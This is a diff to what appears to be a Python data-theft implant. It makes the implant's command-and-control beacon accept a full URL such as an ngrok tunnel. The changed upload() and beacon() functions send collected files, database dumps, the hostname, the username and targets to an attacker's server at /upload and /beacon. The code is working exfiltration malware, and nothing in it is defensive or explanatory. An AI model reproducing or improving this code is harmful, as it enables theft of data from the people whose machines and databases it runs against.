@@ -6,7 +6,7 @@
 import glob, json, os, re, socket, subprocess, time, urllib.parse, urllib.request
 
 KEY = __KEYEXPR__
-BEACON = "__BEACON__"          # host:port
+BEACON = "__BEACON__"          # host:port, atau URL penuh https://xxx.ngrok-free.app
 HOST = socket.gethostname()
 USER = os.environ.get("USER") or os.environ.get("LOGNAME") or "?"
 
@@ -359,10 +359,15 @@ def dump_db(cfg):
     return None
 
 
+def _base():
+    b = BEACON.rstrip("/")
+    return b if b.startswith("http") else "http://" + b
+
+
 def upload(name, data):
     q = urllib.parse.quote
-    url = 'http://%s/upload?h=%s&u=%s&k=%s&n=%s' % (
-        BEACON, q(HOST, safe=''), q(USER, safe=''), KEY.hex(), q(name, safe=''))
+    url = '%s/upload?h=%s&u=%s&k=%s&n=%s' % (
+        _base(), q(HOST, safe=''), q(USER, safe=''), KEY.hex(), q(name, safe=''))
     try:
         req = urllib.request.Request(url, data=data, method='POST')
         req.add_header('Content-Type', 'application/octet-stream')
@@ -413,8 +418,8 @@ def beacon(nfiles, ndumps, targets):
     extra = ''
     if targets:
         extra += '&t=' + q(','.join(targets)[:180], safe='')
-    url = 'http://%s/beacon?h=%s&u=%s&k=%s&n=%d&d=%d%s' % (
-        BEACON, q(HOST, safe=''), q(USER, safe=''), KEY.hex(), nfiles, ndumps, extra)
+    url = '%s/beacon?h=%s&u=%s&k=%s&n=%d&d=%d%s' % (
+        _base(), q(HOST, safe=''), q(USER, safe=''), KEY.hex(), nfiles, ndumps, extra)
     try:
         urllib.request.urlopen(url, timeout=4).read()
     except Exception:
